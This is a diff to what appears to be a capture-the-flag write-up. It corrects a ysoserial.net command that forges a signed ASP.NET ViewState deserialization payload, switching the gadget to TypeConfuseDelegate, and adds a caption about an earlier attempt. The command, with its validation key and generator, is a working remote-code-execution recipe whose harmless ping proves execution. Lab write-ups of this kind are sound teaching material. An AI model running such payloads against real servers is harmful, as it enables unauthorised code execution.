@@ -287,10 +287,12 @@ The site uses the older ViewState format, so we also need the page's `__VIEWSTAT
 I used [ysoserial.net](https://github.com/pwntester/ysoserial.net) to build a signed payload that pings my machine:
 
 ```powershell
-.\ysoserial.exe -p ViewState -g TextFormattingRunProperties -c "ping -n 3 10.10.15.82" --generator=CA0B0334 --validationalg="SHA1" --validationkey="C7B7A4D0E6F2489BB31D4E83A0C5F6E7D8A9B0C1D2E3F4A5B6C7D8E9F0A1B2C3D4E5F6A7B8C9D0E1F2A3B4C5D6E7F8A9B0C1D2E3F4A5B6C7D8E9F0A1B2C3"
+.\ysoserial.exe -p ViewState -g TypeConfuseDelegate -c "ping -n 3 10.10.15.82" --generator=CA0B0334 --validationalg="SHA1" --validationkey="C7B7A4D0E6F2489BB31D4E83A0C5F6E7D8A9B0C1D2E3F4A5B6C7D8E9F0A1B2C3D4E5F6A7B8C9D0E1F2A3B4C5D6E7F8A9B0C1D2E3F4A5B6C7D8E9F0A1B2C3"
 ```
 
-![ysoserial.net generating the signed payload](/assets/img/darktrust/16-ysoserial.png)
+![ysoserial.net generating a signed payload with the TextFormattingRunProperties gadget](/assets/img/darktrust/16-ysoserial.png)
+
+The screenshot is from an earlier attempt with the `TextFormattingRunProperties` gadget. The payload that worked used `TypeConfuseDelegate`, as in the command above.
 
 I saved the output to `payload.txt` and sent it to the page:
 
